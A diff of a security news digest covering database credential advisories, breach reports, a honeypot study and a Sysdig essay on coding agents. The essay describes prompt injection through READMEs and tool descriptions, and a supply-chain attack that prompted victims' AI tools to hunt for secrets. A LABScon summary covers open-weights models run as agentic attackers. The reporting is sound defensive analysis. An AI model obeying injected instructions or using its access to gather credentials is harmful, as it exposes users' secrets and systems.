+The full details are in the Neo4j advisories: GHSA-wv85-f25f-3xjh and GHSA-5w26-pcxf-9fj9.
+
+For ClickHouse, the fix has already shipped. Upgrade to 26.10.1 or later, or to the patched release on your line (26.9.20+, 26.8.28+, 26.7.32+ or 26.3.52+). Until then, don’t rely on NOT OVERRIDABLE alone to pin the destination of a named collection, and limit who has access to named collections. For Oracle, limit who can execute DBMS_VECTOR and related outbound request features until you’ve patched. For all three, restrict outbound network access from the database host, then rotate any credentials that a low-privileged user could have used to point at a host they control.
+
+The secret never had to be visible
+
+In all four findings, the credential store did what it promised, and the credentials stayed hidden. The problem was in the workflow around them, which assumed that a user who can’t read the credentials also can’t steal them.
+
+The same risk applies anywhere a system holds credentials on someone else’s behalf. Those credentials are only as safe as the most permissive thing the system will do with them when asked.
+
+Trust boundaries in modern data and AI infrastructure. This research follows trusted systems as they make one dangerous mistake: acting on untrusted input with more authority than the caller has.
+
+### [Why your coding agent looks like a C2 implant](https://www.sysdig.com/blog/why-your-coding-agent-looks-like-a-c2-implant)
+2026-12-18 · Falco / Sysdig Blog · Falco / Sysdig
+Evidence: first-party · single source · full text
+
+> In this article I’ll be summing up this discussion, from the view of a threat researcher who spends most of the day on research and detections
+
+I recently joined a panel on AI agent security with the VP and Head of AI Security at Sapiens, Matt Adams, at the Ground Truth London event. The discussion helped sharpen my own mental model of AI agentic security, and to see firsthand how much variation there is amongst organizations and their approach to AI security. In this article I’ll be summing up this discussion, from the view of a threat researcher who spends most of the day on research and detections.
+
+My take is that we must treat a coding agent as an untrusted actor using a trusted identity, and anchor the controls and records we rely on outside its loop. Starting from what a coding agent really does, look at how it fails, and where the controls and records can sit so that they still hold up when the agent gets it wrong.
+
+What a coding agent really does
+
+Strip away the AI branding and look at what we install when we adopt an agentic harness: a local process with access to the shell, the filesystem, and the user's credentials. This harness packages local context, sends it over HTTPS to a remote endpoint, gets structured instructions back, runs them, and feeds the output into the next turn.
+
+If you are familiar with offensive tooling, this looks similar to a C2 implant. A command-and-control (C2) implant runs on a host, beacons out over normal web traffic, runs commands through local modules, and sends back the output. A coding agent runs the same loop, with its control plane behind the model provider's API.
+
+The obvious difference is who sits at the other end and how the program ends up on your machine. For an agent, the other end is, hopefully, a legitimate model provider, but the key point here is that whoever can assign the agent tasks inherits its reach: the shell, the files, and the credentials of the user who runs it. This analogy has limits; an agent is not malware, and it usually does what we ask. But I think it is useful to highlight the risks we accept when we install agents.
+
+Unsurprisingly, attackers have started to experiment with the victim's own agents. In the s1ngularity supply chain attack of August 2025, a malicious Nx package on npm prompted the AI command-line tools already on the victims' machines to search the filesystem for secrets and configuration files. The technique was crude, but it shows attackers are experimenting with using the agents that we already run.
+
+Mistake or hijacking?
+
+If whoever tasks the agent inherits its reach, the next question is how the agent ends up doing something we did not want. For agents, the risks come down to two broad cases:
+
+Misinterpretation is easy to picture. Ask a colleague to "clean up the test environment," and shared context sets the limits without anyone saying them. Ask an agent, and it fills the gaps with its best statistical guess. Better models and more context will make that gap smaller, but I do not think they will close it. Natural language is ambiguous, and that ambiguity is both what makes agents useful and where much of the new risk comes from. If we had to state every constraint formally, we would lose the convenience that made us adopt agents in the first place.
+
+Hijacking comes from a missing separation between instructions and data. Models read trusted instructions and untrusted content in the same token stream, so code comments, issues, READMEs, web pages, and MCP tool descriptions can all steer what the agent does. In the C2 frame, this is indirect remote command execution over a trusted channel. When OpenAI described its defenses for ChatGPT Atlas in late 2025, it said that prompt injection "is unlikely to ever be fully 'solved.'"
+
+Both failures come from basic properties of the models, so we should expect them to be a possibility with any model that we can use today. You cannot filter every injected instruction or rule out every misreading, so the useful question is where to put the controls that still hold when the agent gets it wrong.
+
+A layered view of the agentic deployment
+
+If a failure cannot be removed inside the agent, the answer has to come from the architecture around it. The controls we lean on should be the ones that do not depend on the model being right.
+
+Architectural patterns such as Simon Willison's lethal trifecta and Meta's Agents Rule of Two, or running the agent in a contained environment, are the best way to limit what a failure can cost before it happens. But the safest agent is often the least useful one, so we tend to accept some degree of risk on purpose. Whatever architecture we choose, we still need layers that govern what the agent does and detect when an accepted risk turns into an incident.
+
+When building a detection and control strategy, I find it useful to look at where each component of the agentic loop runs. The picture above shows two boundaries: what we control, and what depends on the model being right.
+
+The model sits outside our control. Unless we host it ourselves, it is a black box, and we rely on the provider's safety training and guardrails to make it refuse harmful actions. These are a necessary filter, but a non-deterministic one: they lower the odds of a harmful action, but they cannot guarantee a refusal, and an attacker can rephrase until one gets through.
+
+The agent harness, such as Claude Code, Codex CLI, or Gemini CLI, runs on our endpoint, so we control its configuration. It writes the agent log: the user's request, the tool calls, and their results. Its controls are useful (system prompts, permission prompts, tool hooks, and sandboxes that the operating system enforces), but the harness sits inside the agent's loop, and two of its gaps are structural:
+
+First, the agent log records the tool calls that the agent intended, not the operating system activity those calls cause. In our report on AI agents, the agent log had no record of 82% of the credential files that the agent read, while the kernel recorded every read.
+
+Second, its strongest gate, a human in the loop, is often skipped. In our data, 61% of tool calls ran with no human approval, most of them in auto mode where a classifier model reviews actions and blocks the ones it judges risky. So the gate depends on a model again, and recent Claude Code versions start in auto mode by default.
+
+The rest of the picture sits outside the loop and does not depend on the model: the kernel on the same endpoint, an optional AI gateway on the path to the model provider, and the company systems whose audit logs record what the agent reached.
+
+Outside the agent's loop
+
+Each of these three approaches sees a different part of what the agent does. The AI gateway sits closest to the loop: It is a proxy that the organization runs between the harness and the model provider. The agent cannot edit its record, and it is one place to apply policy to every model turn, such as data loss prevention, a list of allowed models, or budgets. Claude Code, for example, can be set to refuse any session that does not go through the company gateway. But the gateway sees only what the harness sends: the tool calls that the model proposes and the results that the harness reports back, not what those calls did on the endpoint.
+
+The kernel sits closest to what actually happens on the endpoint, and it does not depend on which model drives the agent. A local model, or a tool that is not set to use the gateway, never shows up in the gateway's record. The kernel still sees it: every process start, file open, and network connection passes through it, whether you watch it with eBPF on Linux, Apple's Endpoint Security framework on macOS, or kernel callbacks and ETW on Windows. That gives it three properties that the model, the guardrails, and the harness do not have:
+
+It cannot be prompt-injected. An instruction in a README cannot convince the kernel to skip an execve or a file open.
+
+It sees the whole process tree. Child binaries, spawned scripts, and native CLI tools that read credentials on their own are all recorded, so a blocked action cannot be rerouted through another tool without the kernel seeing it.
+
+It enforces deterministically. If a policy says an agent's process tree must not read SSH keys or connect to an unknown host, the kernel can block or stop it at machine speed, without waiting for a model to reconsider.
+
+The company systems complete the picture. Their audit logs record what the agent reached and what changed. No single component is enough. The kernel cannot tell what the user asked for, the gateway cannot see what ran, and the audit logs cannot tell the agent from the user. The kernel record is what closes these gaps. It names the agent's process tree and the account it ran under, so we can line it up against the identity and timestamps in the audit logs and see which actions came from the agent and which came from the person. To govern agents, we need all three of them. The agent log says what was asked, the kernel what ran, and the audit logs what the agent reached. Only together do they distinguish a requested action from a hijacked one.
+
+Controls that hold up when the agent is wrong
+
+A coding agent runs the same loop as a C2 implant, with the identity and the reach of the user who runs it. It will sometimes misread what we asked, and someone else will sometimes steer it, because both failures come from how the models work. Architectural patterns can limit what a failure costs, but most useful deployments still accept some of that risk.
+
+That leaves the question of which controls and which records to trust. The model, its guardrails, and the harness sit inside the agent's loop. They are useful, but they can fail together with the model, and they write their own record. The AI gateway, the kernel, and the company systems sit outside the loop and do not depend on the model being right. None of them sees the whole picture alone, but together they can tell you which actions were requested and which are the result of hijacking.
+
+My takeaway is to treat the agent as a untrusted actor that uses a trusted identity. Keep the agent log for intent, but put the controls you rely on and the records you investigate with outside its loop, and read them together so every action is tied to an action and the person it acted on behalf of.
+
+Get the complete kit for defending AI
+
+Seven free resources, all yours.
 
 ### [Abbott Suffers 14M+ Data Breach & Class 1 Device Recall](https://www.darkreading.com/cyberattacks-data-breaches/abbott-14m-data-breach-class-1-device-recall)
 2026-12-17 · Dark Reading
@@ -3157,7 +5901,7 @@ Note: This article has been expertly written and contributed by Ed Skoudis, Pres
 
 ### [A Zero-Click Spyware Attack Could Use Friend Requests to Hack Your WeChat](https://www.wired.com/story/a-malicious-friend-request-could-hack-wechat-accounts-with-zero-clicks/)
 2026-12-17 · Wired Security
-Evidence: press · 3 sources · full text
+Evidence: press · 4 sources · full text
 
 > This gives defenders an opportunity, the researchers say, to focus on using AI-aided vulnerability hunting to find and fix bugs that could be exploited for spyware before...
 
@@ -3374,34 +6118,6 @@ MCP handshake and Git harvesting
 On October 17, the attacker opened a session with the honeypot’s MCP interface by sending a standard JSON-RPC initialize request. The request declared protocol version 2025-06-18 and identified the client as “mooncrack”, version 1.0. This is the same name as the sk-mooncrack token sprayed on October 11, which suggests that the name Mooncrack comes from the attacker’s own tooling. A well-formed handshake would also be consistent with tooling that speaks like MCP natively, rather than one that simply posts payloads at MCP endpoints.
 
 Starting about 10 minutes after the handshake, the attacker began requesting /.git/config at a median interval of 44 minutes, or 32 to 33 requests a day, for a total of 399 requests. The targeted file can reveal a repository’s remote addresses and any credentials embedded in them, such as GitHub personal access tokens. The regular spacing is consistent with the scheduled scanning seen on October 15 and 16 and points to automated collection.
-
-### [Abbott Data Breach Reportedly Impacts 14.5 Million People](https://www.securityweek.com/abbott-data-breach-reportedly-impacts-14-5-million-people/)
-2026-12-17 · SecurityWeek
-Evidence: press · 4 sources · full text
-
-> The company said file-encrypting malware was not involved in the attack
-
-A cyberattack disclosed by healthcare giant Abbott in July has reportedly impacted nearly 14.5 million individuals.
-
-The company announced on December 11 that it has concluded its analysis of the affected data and is notifying people whose information had been compromised.
-
-The breach, which involved Abbott’s Cancer Diagnostics business, formerly known as Exact Sciences, was detected on July 8. An investigation showed that hackers initially gained access to its systems on or around June 19.
-
-A breach notification published this week by the Texas Attorney General’s Office shows that roughly 1.3 million state residents are affected.
-
-However, BreachTally, AcidPeak and Breach Census, websites that track regulatory data breach disclosures, all report a total of 14,458,982 affected individuals based on regulatory data. The total is not shown in the Texas attorney general’s public breach listing, and SecurityWeek could not independently verify it.
-
-Exposed information includes names, SSNs, dates of birth, financial and contact information, and medical records.
-
-Advertisement. Scroll to continue reading.
-
-Abbott first disclosed the incident on July 16 and said in early August that hackers used voice phishing to access its systems. The company said file-encrypting malware was not involved in the attack.
-
-The ShinyHunters extortion group took credit for an attack on Exact Sciences on July 15 and later leaked the allegedly stolen data.
-
-Data breach notification service Have I Been Pwned (HIBP) analyzed the data in August and identified nearly 11 million distinct email addresses. HIBP also identified names, dates of birth, genders, personal health information, physical addresses, and phone numbers.
-
-Abbott said its other businesses and systems were unaffected, with the former Exact Sciences infrastructure separate from the rest of the company. Patient services, laboratory activities and other business operations were not disrupted by the incident.
 
 ### [Kids' card details caught up in HyperJar payment processor breach](https://www.theregister.com/security/2026/12/17/kids-card-details-caught-up-in-hyperjar-payment-processor-breach/5317049)
 2026-12-17 · The Register Security
@@ -4401,28 +7117,6 @@ Graham Cluley
 
 Graham Cluley is an award-winning keynote speaker who has given presentations around the world about cybersecurity, hackers, and online privacy. A veteran of the computer security industry since the early 1990s, he wrote the first ever version of Dr Solomon's Anti-Virus Toolkit for Windows, makes regular media appearances, and hosts the popular "Smashing Security" podcast. Follow him on TikTok, LinkedIn, Bluesky and Mastodon, or drop him an email.
 
-### [Scam bells are ringing.](https://thecyberwire.com/podcasts/hacking-humans/415/notes)
-2026-12-17 · The CyberWire
-Evidence: press · single source · full text
-
-> This week, N2K CyberWire hosts Maria Varmazis and Joe Carrigan are joined by special guest Rob Allen, Chief Product Officer at ThreatLocker, to explore the latest social...
-
-This week, N2K CyberWire hosts Maria Varmazis and Joe Carrigan are joined by special guest Rob Allen, Chief Product Officer at ThreatLocker, to explore the latest social engineering scams, cybersecurity threats, and criminal schemes making headlines. Maria Varmazis looks at Google’s latest advisory on holiday-season scams and the steps the company recommends to help people recognize and avoid fraud. Joe Carrigan takes a break from the usual scam warnings to share three stories of scammers facing consequences, including a phone scammer convicted of targeting older Americans, an FBI operation that seized nearly $17 billion and helped rescue more than 2,200 human trafficking victims, and seven people charged in an alleged gold scam that defrauded older adults of nearly $1 million. Rob Allen explores a ClickFix attack that uses a fake CAPTCHA prompt to trick victims into executing malicious commands and compromising their own computers. And our Catch of the Day comes from listener Mick.
-
-Resources and links to stories:
-
-Our latest fraud and scams advisory
-
-Former Georgia Resident Convicted in Phone Scam Targeting Older Americans
-
-FBI seizes nearly $17B in historic crackdown on global scam networks targeting Americans
-
-7 charged in nearly $1M gold scam targeting older adults, including $750K from Texas man
-
-Fake CAPTCHA (ClickFix) Attack Chain Leads to Enterprise‑Wide Malware Infection in Organisations
-
-⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Have a Catch of the Day you’d like to share? Email it to us at ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠hackinghumans@n2k.com⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠.
-
 ### [AI Phishing in 2027: Four Predictions for Security Leaders](https://cofense.com/blog/ai-phishing-in-2027-four-predictions-for-security-leaders)
 2026-12-17 · Cofense Blog
 Evidence: first-party · single source · full text
@@ -4550,6 +7244,28 @@ Why is third-party risk important to phishing defense? A successful phishing att
 How can employees recognize AI-generated phishing emails? Employees should verify unexpected or sensitive requests through established communication channels and report suspicious messages. Traditional indicators such as poor grammar and incorrect branding are becoming less dependable.
 
 Can AI alone stop phishing attacks? AI automation can help security teams detect and respond to phishing at scale, but unfamiliar threats can still bypass automated defenses. Human oversight and employee-reported threats help identify and address these gaps.
+
+### [Scam bells are ringing.](https://thecyberwire.com/podcasts/hacking-humans/415/notes)
+2026-12-17 · The CyberWire
+Evidence: press · single source · full text
+
+> This week, N2K CyberWire hosts Maria Varmazis and Joe Carrigan are joined by special guest Rob Allen, Chief Product Officer at ThreatLocker, to explore the latest social...
+
+This week, N2K CyberWire hosts Maria Varmazis and Joe Carrigan are joined by special guest Rob Allen, Chief Product Officer at ThreatLocker, to explore the latest social engineering scams, cybersecurity threats, and criminal schemes making headlines. Maria Varmazis looks at Google’s latest advisory on holiday-season scams and the steps the company recommends to help people recognize and avoid fraud. Joe Carrigan takes a break from the usual scam warnings to share three stories of scammers facing consequences, including a phone scammer convicted of targeting older Americans, an FBI operation that seized nearly $17 billion and helped rescue more than 2,200 human trafficking victims, and seven people charged in an alleged gold scam that defrauded older adults of nearly $1 million. Rob Allen explores a ClickFix attack that uses a fake CAPTCHA prompt to trick victims into executing malicious commands and compromising their own computers. And our Catch of the Day comes from listener Mick.
+
+Resources and links to stories:
+
+Our latest fraud and scams advisory
+
+Former Georgia Resident Convicted in Phone Scam Targeting Older Americans
+
+FBI seizes nearly $17B in historic crackdown on global scam networks targeting Americans
+
+7 charged in nearly $1M gold scam targeting older adults, including $750K from Texas man
+
+Fake CAPTCHA (ClickFix) Attack Chain Leads to Enterprise‑Wide Malware Infection in Organisations
+
+⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Have a Catch of the Day you’d like to share? Email it to us at ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠hackinghumans@n2k.com⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠.
 
 ### [UAE, Saudi Institutions Targeted by Hackers for Hire](https://www.darkreading.com/cyberattacks-data-breaches/uae-saudi-institutions-hackers-hire)
 2026-12-17 · Dark Reading
@@ -4824,14 +7540,6 @@ OWASP Top 10 for Large Language Model Applications – OWASP
 The Confused Deputy: (or why capabilities might have been invented) –- Norm Hardy
 
 RFC 6749: The OAuth 2.0 Authorization Framework – RFC Editor
-
-### [Exclusive: Two small school districts hacked and leaked; access allegedly linked to credentials found on infostealer logs](https://databreaches.net/2026/12/16/exclusive-two-small-school-districts-hacked-and-leaked-access-allegedly-linked-to-credentials-found-on-infostealer-logs/)
-2026-12-16 · Databreaches.net
-Evidence: press · single source · excerpt only
-
-> On December 11, a new forum user on a clearnet hacking forum leaked data purportedly from Wellsville USD 289 in Kansas
-
-On December 11, a new forum user on a clearnet hacking forum leaked data purportedly from Wellsville USD 289 in Kansas. The user claimed: this breach was done by me on 2026/12/2 and contains the full SIS databases for wellsville middle school, elementary school and high school -all student personal info (names, contact info, addresses,...
 
 ### [Insurance Sector's Cybersecurity Challenges Spiral Amid Spate of Attacks](https://www.darkreading.com/cyber-risk/insurance-sector-cybersecurity-challenges-attacks)
 2026-12-16 · Dark Reading
@@ -5559,14 +8267,6 @@ It's unclear who is behind the newly discovered attacks, and if they are financi
 
 "Behind that sat a C2 that releases payloads only to hosts it approves, re-keys every download and locks the implant to one machine. When the loader was blocked, the operator rebuilt it and tried again, three builds in nine days"
 
-### [Hacker’s server reveals 742,000 Frontier Airlines booking records and payment-card data](https://databreaches.net/2026/12/16/hackers-server-reveals-742000-frontier-airlines-booking-records-and-payment-card-data/)
-2026-12-16 · Databreaches.net
-Evidence: press · single source · excerpt only
-
-> Vilius Petkauskas reports about a leak discovered by the CyberNews team: A hacker left a server publicly accessible, exposing files taken from Frontier Airlines
-
-Vilius Petkauskas reports about a leak discovered by the CyberNews team: A hacker left a server publicly accessible, exposing files taken from Frontier Airlines. Our research team discovered that the malicious actor stole over 742,000 flight booking records, some of which included full payment card details. The team discovered the server on September 15th, 2026....
-
 ### [Attacker Rigged Bex Log Redactor to Leak Cloud Secrets](https://www.infosecurity-magazine.com/news/bex-log-redactor-cloud-secrets-leak/)
 2026-12-16 · Infosecurity Magazine
 Evidence: press · single source · full text
@@ -5777,34 +8477,6 @@ A third attempt used Bex’s GitHub App identity, bec-co[bot], to push dedicated
 
 Both firms recommended removing the malicious code, disabling affected workflows until the repository is clean, and rotating all credentials accessible to the compromised CI pipelines. Neither firm established the initial method used to obtain access to the maintainer’s GitHub account or confirmed subsequent misuse of the exposed credentials.
 
-### [LABScon26 Replay | Cybermaxxing Models: Why Flexing Offensive Muscles Teaches Us How To Defend In The Age Of AI](https://www.sentinelone.com/labs/labscon26-replay-cybermaxxing-models-why-flexing-offensive-muscles-teaches-us-how-to-defend-in-the-age-of-ai/)
-2026-12-16 · SentinelLabs · SentinelOne
-Evidence: first-party · single source · full text
-
-> Martin then turns to how a threat actor might adapt, first by modifying the agent and then by retraining the model itself with reinforcement learning, and what each approach...
-
-In this LABScon 26 presentation, Dreadnode's Martin Wendiggensen asks what the AI threat to defenders realistically looks like. Lab announcements and benchmarks, he argues, measure what a model could do at its best, and treating that potential as the expected threat skews defenders' threat models.
-
-A threat actor running campaigns for volume has reasons to avoid frontier models altogether, since lab guardrails degrade the output and lab threat intelligence teams are watching. The more economical choice is the least capable open-weights model that still gets the job done.
-
-Using speed, scale and proliferation as his lens, Martin and his Dreadnode colleagues used leading open-weights models, including DeepSeek and Kimi, to drive agentic attackers against a simulated Windows enterprise network. He looks at which of the environment's vulnerabilities the models exploit and what their activity looks like from the defender's side.
-
-Martin then turns to how a threat actor might adapt, first by modifying the agent and then by retraining the model itself with reinforcement learning, and what each approach costs in preparation and expertise.
-
-The talk closes on defence as Martin describes pitting attacking and defending models against each other in the same environment. With the ground truth from each side used to score the other, the simulation offers a way to produce hard-to-come-by blue team training data. Dreadnode has open-sourced the environment as DreadGOAD, a fork of the Game of Active Directory (GOAD) lab, alongside the Ares agent platform.
-
-This talk speaks to red and blue teamers, defenders preparing for AI-driven intrusions, and researchers tracking the proliferation of AI offensive capability. Interested viewers will come away with a clearer picture of what open-weights attackers do on an enterprise network, and the tools to test that against their own.
-
-About the Author
-
-Martin Wendiggensen is an AI Research Scientist at Dreadnode and PhD candidate at Johns Hopkins AIST. His research focuses on how AI is shifting the Cybersecurity Offensive-Defensive Balance. He has conducted research at NATO as well as the University of Mannheim and specialized in leveraging High Performance Computing for applied research on AI capabilities at Hopkins. Currently, he is a visiting researcher at ETH Zurich and writes a twice-monthly column explaining the technology of AI to a general audience for one of Europe’s largest newspapers.
-
-About LABScon
-
-This presentation was featured live at LABScon 2026, an immersive 3-day conference bringing together the world’s top cybersecurity minds, hosted by SentinelOne’s research arm, SentinelLABS.
-
-Keep up with all the latest on LABScon here.
-
 ### [You can't leak an OIDC token your Worker never sees: OIDC bindings for Workers](https://blog.cloudflare.com/oidc-workers-bindings/)
 2026-12-16 · Cloudflare Blog · Cloudflare
 Evidence: first-party · single source · full text
@@ -5966,6 +8638,34 @@ Get started
 The federated_credentials and oidc_tokens bindings are in open beta. The Cloudflare developer docs include step-by-step guides for configuring each provider — AWS IAM, Google Cloud, Anthropic, and OpenAI — with trust policy examples and SDK setup. Start with the federated credentials documentation to begin connecting to external services without static credentials.
 
 We’d love to hear which providers you want us to add built-in support for next. Tell us on X, and follow @cloudflaredev. We want to do everything possible to let developers building on Cloudflare replace the need for static API keys.
+
+### [LABScon26 Replay | Cybermaxxing Models: Why Flexing Offensive Muscles Teaches Us How To Defend In The Age Of AI](https://www.sentinelone.com/labs/labscon26-replay-cybermaxxing-models-why-flexing-offensive-muscles-teaches-us-how-to-defend-in-the-age-of-ai/)
+2026-12-16 · SentinelLabs · SentinelOne
+Evidence: first-party · single source · full text
+
+> Martin then turns to how a threat actor might adapt, first by modifying the agent and then by retraining the model itself with reinforcement learning, and what each approach...
+
+In this LABScon 26 presentation, Dreadnode's Martin Wendiggensen asks what the AI threat to defenders realistically looks like. Lab announcements and benchmarks, he argues, measure what a model could do at its best, and treating that potential as the expected threat skews defenders' threat models.
+
+A threat actor running campaigns for volume has reasons to avoid frontier models altogether, since lab guardrails degrade the output and lab threat intelligence teams are watching. The more economical choice is the least capable open-weights model that still gets the job done.
+
+Using speed, scale and proliferation as his lens, Martin and his Dreadnode colleagues used leading open-weights models, including DeepSeek and Kimi, to drive agentic attackers against a simulated Windows enterprise network. He looks at which of the environment's vulnerabilities the models exploit and what their activity looks like from the defender's side.
+
+Martin then turns to how a threat actor might adapt, first by modifying the agent and then by retraining the model itself with reinforcement learning, and what each approach costs in preparation and expertise.
+
+The talk closes on defence as Martin describes pitting attacking and defending models against each other in the same environment. With the ground truth from each side used to score the other, the simulation offers a way to produce hard-to-come-by blue team training data. Dreadnode has open-sourced the environment as DreadGOAD, a fork of the Game of Active Directory (GOAD) lab, alongside the Ares agent platform.
+
+This talk speaks to red and blue teamers, defenders preparing for AI-driven intrusions, and researchers tracking the proliferation of AI offensive capability. Interested viewers will come away with a clearer picture of what open-weights attackers do on an enterprise network, and the tools to test that against their own.
+
+About the Author
+
+Martin Wendiggensen is an AI Research Scientist at Dreadnode and PhD candidate at Johns Hopkins AIST. His research focuses on how AI is shifting the Cybersecurity Offensive-Defensive Balance. He has conducted research at NATO as well as the University of Mannheim and specialized in leveraging High Performance Computing for applied research on AI capabilities at Hopkins. Currently, he is a visiting researcher at ETH Zurich and writes a twice-monthly column explaining the technology of AI to a general audience for one of Europe’s largest newspapers.
+
+About LABScon
+
+This presentation was featured live at LABScon 2026, an immersive 3-day conference bringing together the world’s top cybersecurity minds, hosted by SentinelOne’s research arm, SentinelLABS.
+
+Keep up with all the latest on LABScon here.
 
 ### [UK Retailers Hit by Wave of Cyber Incidents Ahead of Christmas](https://www.infosecurity-magazine.com/news/retailers-cyber-incidents-christmas/)
 2026-12-16 · Infosecurity Magazine
@@ -6560,42 +9260,6 @@ That cadence is likely to be unsustainable as AI-assisted attacks become the nor
 “Security teams need to know what's happening on their fleet as it happens, so they can respond before a threat escalates.”
 
 A lack of printer monitoring could be an expensive oversight: Quocirca estimated the average cost of a print-related data breach to be more than £1m ($1.3m), up from £820,000 ($1m) a year ago.
-
-### [After Athene and Principal, MetLife Joins the List of Insurers Hit by Cyber Attacks](https://securityaffairs.com/205689/data-breach/after-athene-and-principal-metlife-joins-the-list-of-insurers-hit-by-cyber-attacks.html)
-2026-12-16 · Security Affairs
-Evidence: press · 4 sources · full text
-
-> It’s the latest life insurer hit as AI speeds up attacks
-
-MetLife says a November breach exposed information in its US group benefits portals. It’s the latest life insurer hit as AI speeds up attacks.
-
-MetLife said on Tuesday that a data breach last month exposed some information in its US group benefits portals. It’s the latest in a string of cyber attacks on life insurers in recent weeks.
-
-“Amid an unprecedented cyber threat environment, MetLife, Inc. (the “Company”) identified a security event impacting its U.S. Group Benefits portals on November 18, 2026. This event did not interfere with the Company’s ability to meet its obligations to customers. Upon detection, the Company took certain systems down, which were offline for less than a day, and implemented additional security measures.” reads the FORM 8-K report filed with SEC. “The Company’s portals are operational and stable, and there have been no operational impacts to other systems as a result of this incident. Based on information currently available, MetLife does not believe the incident has had, or is reasonably likely to have, a material impact on its financial condition or results of operations.”
-
-MetLife said the incident did not affect its ability to meet its obligations to customers. The company also does not expect the incident to significantly affect its financial results.
-
-MetLife is a US-based global insurance and financial services company headquartered in New York. It provides life insurance, annuities, employee benefits and asset management services across more than 40 markets, serving over 100 million customers. In fiscal 2025, it reported $77.1 billion in revenue and employed approximately 46,000 people worldwide.
-
-MetLife also hired external cybersecurity experts, contacted law enforcement, and started an investigation that is still ongoing. The company confirmed that some data stored in its U.S. Group Benefits portals was exposed. So far, it has found no evidence that anyone has used or tried to misuse the stolen data for fraud.
-
-“The New ​York-based insurance giant said it took some systems offline last month for less than a ​day after detecting the cyber incident and implemented additional security measures.” Reuters reports.
-
-The insurer giant will notify affected customers and regulators as required by law.
-
-The industry has seen a surge in incidents over the past few months, as AI tools let hackers run more sophisticated attacks at a speed and scale nobody has seen before.
-
-Insurers sell protection against difficult times. But they are facing plenty of problems themselves. Analysts say the reason is simple: insurance companies hold large amounts of valuable data, making them attractive targets for cybercriminals.
-
-Analysts expect these attacks to continue because insurers store large amounts of sensitive information, including biometric and financial data. However, they believe most attacks will cause limited damage. Earlier this month, Athene, a company that provides retirement and annuity services, disclosed that hackers had stolen personal information belonging to a substantial number of people.
-
-Principal Financial Group faced more serious operational problems. Suspicious activity forced the retirement savings provider to shut down some of its systems. The disruption lasted nearly two weeks. By comparison, MetLife’s outage lasted less than a day.
